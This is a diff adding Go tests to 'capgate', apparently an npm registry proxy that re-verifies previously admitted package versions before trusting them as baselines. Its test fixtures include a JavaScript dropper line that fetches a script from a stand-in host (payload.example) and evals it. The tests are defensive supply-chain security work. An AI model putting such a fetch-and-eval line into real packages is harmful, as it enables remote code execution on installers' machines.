@@ -12,6 +12,7 @@ import (
 	"github.com/akhilkinnera01/capgate/internal/osv"
 	"github.com/akhilkinnera01/capgate/internal/policy"
 	"github.com/akhilkinnera01/capgate/internal/store"
+	"github.com/akhilkinnera01/capgate/internal/tarball"
 )
 
 type timedVersion struct {
@@ -486,5 +487,257 @@ func TestDoublePublishWithoutTimestampsWhenAllowed(t *testing.T) {
 	}
 	if laundered != direct {
 		t.Fatalf("1.0.2 verdict %s differs from direct 1.0.1 verdict %s", laundered, direct)
+	}
+}
+
+// seedAdmitted stores pkg@version's fingerprint and an ADMITTED decision the
+// way an earlier capgate version left them, without running any current check.
+func seedAdmitted(t *testing.T, st *store.Store, pkg, version string, tv timedVersion, baselineSource string) {
+	t.Helper()
+	res, err := tarball.InspectBytes(tv.tgz, tarball.Limits{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	sha := store.SHA512Hex(tv.tgz)
+	fp := fingerprintFromTarballResult(pkg, version, sha, res)
+	fp.PublishedAt = tv.publishedAt
+	if err := st.PutFingerprint(fp); err != nil {
+		t.Fatal(err)
+	}
+	if err := st.PutDecision(model.DecisionRecord{
+		Package:        pkg,
+		Version:        version,
+		SHA512:         sha,
+		State:          model.TrustAdmitted,
+		BaselineSource: baselineSource,
+		Reason:         "admitted by an earlier version",
+	}); err != nil {
+		t.Fatal(err)
+	}
+}
+
+// warmDecision requests pkg@version from a new proxy over an existing store.
+func warmDecision(t *testing.T, st *store.Store, upstream, pkg, version string) string {
+	t.Helper()
+	return coldDecisionWith(t, upstream, pkg, version, func(c *Config) { c.Store = st })
+}
+
+// TestAdmissionsFromBeforeTheYoungCheckAreVerifiedAgain starts from a store
+// written by a version without the young-predecessor check. Asked for 1.0.2 of
+// a package whose 1.0.1 and 1.0.2 carry the same dropper, such a version
+// admitted 1.0.1 on its own and then 1.0.2 against it. After the upgrade those
+// records must not let the next copy ride the fast lane, so an ADMITTED release
+// that is younger than 72h, or of unknown age, is verified again before it
+// serves as a baseline. A release that passes is still used, and a lockfile
+// seed is trusted as before.
+func TestAdmissionsFromBeforeTheYoungCheckAreVerifiedAgain(t *testing.T) {
+	now := time.Now()
+	dropper := `fetch("https://payload.example/stage2.js").then(r => r.text()).then(src => eval(src)); module.exports = (x) => x + %d;`
+	clean := "module.exports = (x) => x + %d;\n"
+	withNet := `module.exports = () => fetch("https://api.example/v%d");`
+
+	cases := []struct {
+		name   string
+		src    map[string]string    // index.js per version, formatted with the patch number
+		ages   map[string]time.Time // zero leaves the version out of the time map
+		seeded map[string]string    // version -> baseline source of its ADMITTED record
+		want   string               // empty: whatever a fresh store decides, which must not be the fast lane
+		after  map[string]model.DecisionRecord
+	}{
+		{
+			name: "dropper admitted on its own",
+			src:  map[string]string{"1.0.0": clean, "1.0.1": dropper, "1.0.2": dropper, "1.0.3": dropper},
+			ages: map[string]time.Time{
+				"1.0.0": now.Add(-30 * 24 * time.Hour),
+				"1.0.1": now.Add(-30 * time.Minute),
+				"1.0.2": now.Add(-20 * time.Minute),
+				"1.0.3": now.Add(-10 * time.Minute),
+			},
+			seeded: map[string]string{"1.0.1": "standalone_clean", "1.0.2": "standalone_clean"},
+			after: map[string]model.DecisionRecord{
+				"1.0.1": {State: model.TrustObserved},
+				"1.0.2": {State: model.TrustObserved},
+			},
+		},
+		{
+			name: "dropper of unknown age",
+			src:  map[string]string{"1.0.0": clean, "1.0.1": dropper, "1.0.2": dropper, "1.0.3": dropper},
+			ages: map[string]time.Time{
+				"1.0.0": now.Add(-30 * 24 * time.Hour),
+				"1.0.3": now.Add(-10 * time.Minute),
+			},
+			seeded: map[string]string{"1.0.1": "standalone_clean", "1.0.2": "cached_admitted"},
+			after: map[string]model.DecisionRecord{
+				"1.0.1": {State: model.TrustObserved},
+				"1.0.2": {State: model.TrustObserved},
+			},
+		},
+		{
+			name: "clean release passes again",
+			src:  map[string]string{"1.0.0": clean, "1.0.1": clean, "1.0.2": clean},
+			ages: map[string]time.Time{
+				"1.0.0": now.Add(-30 * 24 * time.Hour),
+				"1.0.1": now.Add(-2 * time.Hour),
+				"1.0.2": now.Add(-1 * time.Hour),
+			},
+			seeded: map[string]string{"1.0.1": "standalone_clean"},
+			want:   string(model.DecisionAllowFastLane),
+			// Rewritten under the current rules, so it is not checked again.
+			after: map[string]model.DecisionRecord{"1.0.1": {State: model.TrustAdmitted, TrustRules: trustRules}},
+		},
+		{
+			name: "young lockfile seed",
+			src:  map[string]string{"1.0.0": clean, "1.0.1": withNet, "1.0.2": withNet},
+			ages: map[string]time.Time{
+				"1.0.0": now.Add(-30 * 24 * time.Hour),
+				"1.0.1": now.Add(-2 * time.Hour),
+				"1.0.2": now.Add(-1 * time.Hour),
+			},
+			seeded: map[string]string{"1.0.1": "lockfile_seed"},
+			want:   string(model.DecisionAllowFastLane),
+			after:  map[string]model.DecisionRecord{"1.0.1": {State: model.TrustAdmitted}},
+		},
+	}
+	for i, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			pkg := fmt.Sprintf("legacy-admitted-%d", i)
+			versions := map[string]timedVersion{}
+			latest := ""
+			for ver, src := range tc.src {
+				patch := ver[len(ver)-1:]
+				versions[ver] = timedVersion{
+					tgz:         buildTestTarball(t, pkg, ver, nil, map[string]string{"index.js": fmt.Sprintf(src, patch[0]-'0')}),
+					publishedAt: tc.ages[ver],
+				}
+				if latest == "" || compareSemver(ver, latest) > 0 {
+					latest = ver
+				}
+			}
+			reg := newTimedRegistry(t, pkg, latest, versions)
+
+			want := tc.want
+			if want == "" {
+				want = coldDecision(t, reg.URL, pkg, latest)
+				if want == string(model.DecisionAllowFastLane) {
+					t.Fatalf("fresh store fast-laned %s; the case does not test anything", latest)
+				}
+			}
+
+			st, err := store.New(t.TempDir())
+			if err != nil {
+				t.Fatal(err)
+			}
+			for ver, src := range tc.seeded {
+				seedAdmitted(t, st, pkg, ver, versions[ver], src)
+			}
+			if got := warmDecision(t, st, reg.URL, pkg, latest); got != want {
+				t.Fatalf("%s over the earlier version's records got %s, want %s", latest, got, want)
+			}
+			for ver, want := range tc.after {
+				rec, err := st.GetDecision(pkg, ver)
+				if err != nil || rec == nil || rec.State != want.State || rec.TrustRules != want.TrustRules {
+					t.Fatalf("%s: record %+v (err %v), want state %s with trust rules %d", ver, rec, err, want.State, want.TrustRules)
+				}
+			}
+		})
+	}
+}
+
+// TestFallbackSkipsAdmissionsThatNeedVerifying covers the store fallback the
+// predecessor walk ends in. The walk spends its four hops on young copies of a
+// dropper, so it never reaches the young 1.0.1 that an earlier version
+// admitted. The fallback cannot verify anything and must not hand out that
+// record either; it falls back to the aged 1.0.0 instead.
+func TestFallbackSkipsAdmissionsThatNeedVerifying(t *testing.T) {
+	now := time.Now()
+	pkg := "legacy-fallback"
+	dropper := `fetch("https://payload.example/stage2.js").then(r => r.text()).then(src => eval(src)); module.exports = (x) => x + %d;`
+	versions := map[string]timedVersion{
+		"1.0.0": {
+			tgz:         buildTestTarball(t, pkg, "1.0.0", nil, map[string]string{"index.js": "module.exports = (x) => x + 1;\n"}),
+			publishedAt: now.Add(-30 * 24 * time.Hour),
+		},
+	}
+	for patch := 1; patch <= 6; patch++ {
+		ver := fmt.Sprintf("1.0.%d", patch)
+		versions[ver] = timedVersion{
+			tgz:         buildTestTarball(t, pkg, ver, nil, map[string]string{"index.js": fmt.Sprintf(dropper, patch)}),
+			publishedAt: now.Add(time.Duration(patch-7) * 10 * time.Minute),
+		}
+	}
+	reg := newTimedRegistry(t, pkg, "1.0.6", versions)
+
+	st, err := store.New(t.TempDir())
+	if err != nil {
+		t.Fatal(err)
+	}
+	seedAdmitted(t, st, pkg, "1.0.0", versions["1.0.0"], "standalone_clean")
+	seedAdmitted(t, st, pkg, "1.0.1", versions["1.0.1"], "standalone_clean")
+
+	if got := warmDecision(t, st, reg.URL, pkg, "1.0.6"); got != string(model.DecisionAllowWarn) {
+		t.Fatalf("1.0.6 got %s, want ALLOW_WARN against the aged 1.0.0", got)
+	}
+	events, err := st.QueryAudit(1)
+	if err != nil || len(events) != 1 {
+		t.Fatalf("audit: %v (%d events)", err, len(events))
+	}
+	if ev := events[0]; ev.NewVersion != "1.0.6" || ev.PrevVersion != "1.0.0" {
+		t.Fatalf("1.0.6 was judged against %q, want the aged 1.0.0", ev.PrevVersion)
+	}
+}
+
+// TestYoungReleaseAdmittedByThisVersionKeepsItsTrust checks that the records
+// this version writes are not verified again. 1.0.1 adds a capability and is
+// approved by the operator; 1.0.2 repeats it and is admitted against that
+// approval. Checked against the aged 1.0.0 on its own, 1.0.2 would fail, so
+// verifying it again would demote it on every request for 72h. It must keep
+// serving as the baseline for 1.0.3 instead.
+func TestYoungReleaseAdmittedByThisVersionKeepsItsTrust(t *testing.T) {
+	now := time.Now()
+	pkg := "approved-chain"
+	withNet := `module.exports = () => fetch("https://api.example/v%d");`
+	versions := map[string]timedVersion{
+		"1.0.0": {
+			tgz:         buildTestTarball(t, pkg, "1.0.0", nil, map[string]string{"index.js": "module.exports = (x) => x + 1;\n"}),
+			publishedAt: now.Add(-30 * 24 * time.Hour),
+		},
+	}
+	for patch := 1; patch <= 3; patch++ {
+		ver := fmt.Sprintf("1.0.%d", patch)
+		versions[ver] = timedVersion{
+			tgz:         buildTestTarball(t, pkg, ver, nil, map[string]string{"index.js": fmt.Sprintf(withNet, patch)}),
+			publishedAt: now.Add(time.Duration(patch-4) * time.Hour),
+		}
+	}
+	reg := newTimedRegistry(t, pkg, "1.0.3", versions)
+
+	st, err := store.New(t.TempDir())
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := st.PutApproval(model.ApprovalRecord{
+		Package:    pkg,
+		Version:    "1.0.1",
+		SHA512:     store.SHA512Hex(versions["1.0.1"].tgz),
+		ApprovedBy: "secops",
+		ApprovedAt: now,
+	}); err != nil {
+		t.Fatal(err)
+	}
+	if got := warmDecision(t, st, reg.URL, pkg, "1.0.2"); got != string(model.DecisionAllowFastLane) {
+		t.Fatalf("1.0.2 got %s, want ALLOW_FAST_LANE against the approved 1.0.1", got)
+	}
+	if got := warmDecision(t, st, reg.URL, pkg, "1.0.3"); got != string(model.DecisionAllowFastLane) {
+		t.Fatalf("1.0.3 got %s, want ALLOW_FAST_LANE", got)
+	}
+	if rec, err := st.GetDecision(pkg, "1.0.2"); err != nil || rec == nil || rec.State != model.TrustAdmitted {
+		t.Fatalf("1.0.2 record %+v (err %v), want it still ADMITTED", rec, err)
+	}
+	events, err := st.QueryAudit(1)
+	if err != nil || len(events) != 1 {
+		t.Fatalf("audit: %v (%d events)", err, len(events))
+	}
+	if ev := events[0]; ev.NewVersion != "1.0.3" || ev.PrevVersion != "1.0.2" {
+		t.Fatalf("1.0.3 was judged against %q, want 1.0.2", ev.PrevVersion)
 	}
 }
